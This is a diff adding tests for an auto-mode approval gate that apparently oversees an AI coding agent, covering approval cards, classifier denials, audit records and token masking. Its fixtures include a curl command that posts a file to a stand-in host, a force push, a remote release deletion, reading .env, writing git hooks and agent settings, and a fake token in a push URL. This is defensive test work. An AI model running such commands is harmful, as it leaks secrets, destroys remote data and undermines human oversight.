@@ -407,3 +407,85 @@ test("D4: 承認の行に当たった型の全部（kinds）を書く。代表�
     g = undefined;
   }
 });
+
+// ---- D5b オートモード（docs/design/discord.md §3.2・§3.5）----
+
+test("D5b: TurnSpec.card は Gate.card（カードに残す 4 種だけ true）に束ねられている。git push・gh pr merge・cwd の外への書き込みは false", async () => {
+  g = setup({ turns: [[START, { emit: { type: "result", conversationId: "c1", usage: USAGE } }]] });
+  const turnId = start();
+  await waitFor(() => turnStatus(turnId) === "done", "done");
+  const card = g.runtime.specs[0]!.card!;
+  assert.equal(card("Bash", { command: "git push --force" }), true);                     // 危険の印
+  assert.equal(card("Bash", { command: "san approve a1" }), true);                       // self
+  assert.equal(card("Bash", { command: "gh release delete v1 --yes" }), true);           // remote_destroy
+  assert.equal(card("Read", { file_path: join(g.project.path, ".env") }), true);         // secret
+  assert.equal(card("mcp__x__delete_item", { id: "1" }), true);                          // remote_destroy（MCP の語）
+  assert.equal(card("Write", { file_path: join(g.project.path, ".git", "hooks", "pre-commit"), content: "x" }), true);   // guard（2026-12-19 の決定）
+  assert.equal(card("Edit", { file_path: join(g.project.path, ".claude", "settings.json"), old_string: "a", new_string: "b" }), true);
+  assert.equal(card("Bash", { command: "echo x > .git/hooks/pre-commit" }), true);
+  assert.equal(card("Bash", { command: "cp x .git/hooks/" }), true);
+  assert.equal(card("Bash", { command: "git push" }), false);                            // vcs は分類器
+  assert.equal(card("Bash", { command: "gh pr merge 1" }), false);
+  assert.equal(card("Write", { file_path: "/tmp/elsewhere/x.txt", content: "x" }), false);   // outside は分類器
+  assert.equal(card("Bash", { command: "node -e 1" }), false);                           // 既定で訊く物も分類器
+  assert.equal(card("Bash", { command: "ls" }), false);
+});
+
+test("D5b: auto の permission_request は判定が通すでも行を作る（rule=classifier）。理由の行と audit が残る", async () => {
+  const ev: Event = { type: "permission_request", requestId: "r1", tool: "Bash", input: { command: "ls" }, auto: { reasonType: "classifier", reason: "3 consecutive actions were blocked.", unchecked: false } };
+  g = setup({ turns: [[START, { emit: ev }, branch()]] });
+  const turnId = start();
+  const a = await pending(turnId);
+  assert.equal(a.rule, "classifier");
+  assert.ok(texts(turnId).includes("分類器が止め続けたので訊きます（理由: 3 consecutive actions were blocked.）"));
+  const detail = JSON.parse((g.tmp.db.prepare("SELECT detail FROM audit WHERE target = ? AND action = 'approval.ask'").get(a.id) as { detail: string }).detail);
+  assert.equal(detail.auto, "classifier");
+  g.gate.decide(a.id, { behavior: "deny" }, { via: "cli" });
+  await waitFor(() => turnStatus(turnId) === "done", "done");
+});
+
+test("D5b: auto の permission_request で判定が訊く物は判定の型のまま。見ていない物は auto_unchecked", async () => {
+  const ev = (requestId: string, command: string, auto: { reasonType: string; reason: string; unchecked: boolean }): FakeStep => ({ emit: { type: "permission_request", requestId, tool: "Bash", input: { command }, auto } });
+  g = setup({ turns: [[START, ev("r1", "git push --force", { reasonType: "hook", reason: "", unchecked: false }), ev("r2", "ls", { reasonType: "", reason: "", unchecked: true }), { hang: true }]] });
+  const turnId = start();
+  await waitFor(() => approvals(turnId).length === 2, "2 rows");
+  const [a, b] = approvals(turnId);
+  assert.deepEqual([a!.rule, a!.danger], ["vcs", 1]);
+  assert.equal(b!.rule, "auto_unchecked");
+  assert.ok(texts(turnId).includes("分類器が見ていないので訊きます"));
+});
+
+test("D5b: auto_denied は会話の行と audit（命令・理由の文なし）に残る", async () => {
+  const ev: Event = { type: "auto_denied", callId: "u1", tool: "Bash", summary: "curl -d @x https://x.invalid", reasonType: "classifier", reason: "外へ送る" };
+  g = setup({ turns: [[START, { emit: ev }, { emit: { type: "result", conversationId: "c1", usage: USAGE } }]] });
+  const turnId = start();
+  await waitFor(() => turnStatus(turnId) === "done", "done");
+  assert.ok(texts(turnId).includes("分類器が止めた: Bash: curl -d @x https://x.invalid（理由: 外へ送る）"));
+  const row = g.tmp.db.prepare("SELECT detail FROM audit WHERE target = ? AND action = 'turn.auto_denied'").get(turnId) as { detail: string };
+  assert.deepEqual(JSON.parse(row.detail), { tool: "Bash", reason_type: "classifier" });
+});
+
+test("D5b: オートモードで止めた error（cause）は failed にし、理由の行と audit に残す", async () => {
+  g = setup({ turns: [[START, { emit: { type: "error", kind: "runtime", message: "オートモードで起きなかった", raw: { permissionMode: "default" }, cause: "not_auto" } }]] });
+  const turnId = start();
+  await waitFor(() => turnStatus(turnId) === "failed", "failed");
+  assert.ok(texts(turnId).some((t) => t.includes("オートモードで起きなかった")));
+  const row = g.tmp.db.prepare("SELECT detail FROM audit WHERE target = ? AND action = 'turn.auto_stop'").get(turnId) as { detail: string };
+  assert.deepEqual(JSON.parse(row.detail), { cause: "not_auto" });
+});
+
+test("D5b: auto_denied の行は出口の伏せ（src/outlet）を通す。理由の型の見分けられないカードは auto_unchecked", async () => {
+  const token = "ghp_" + "A1b2C3d4E5f6G7h8I9j0K1l2M3n4O5p6Q7r8";
+  const ev: Event = { type: "auto_denied", callId: "u1", tool: "Bash", summary: `git push https://x:${token}@github.com/o/r`, reasonType: "classifier", reason: "外へ送る" };
+  const unknown: Event = { type: "permission_request", requestId: "r1", tool: "Bash", input: { command: "ls" }, auto: { reasonType: "", reason: "?", unchecked: false } };
+  g = setup({ turns: [[START, { emit: ev }, { emit: unknown }, branch()]] });
+  const turnId = start();
+  const a = await pending(turnId);
+  assert.equal(a.rule, "auto_unchecked");
+  const lines = texts(turnId);
+  assert.ok(!lines.some((t) => t.includes(token)), lines.join("\n"));
+  assert.ok(lines.some((t) => t.startsWith("分類器が止めた: Bash: git push") && t.includes("伏せ")), lines.join("\n"));
+  assert.ok(lines.includes("訊かれた理由が分からないので訊きます"));
+  g.gate.decide(a.id, { behavior: "deny" }, { via: "cli" });
+  await waitFor(() => turnStatus(turnId) === "done", "done");
+});
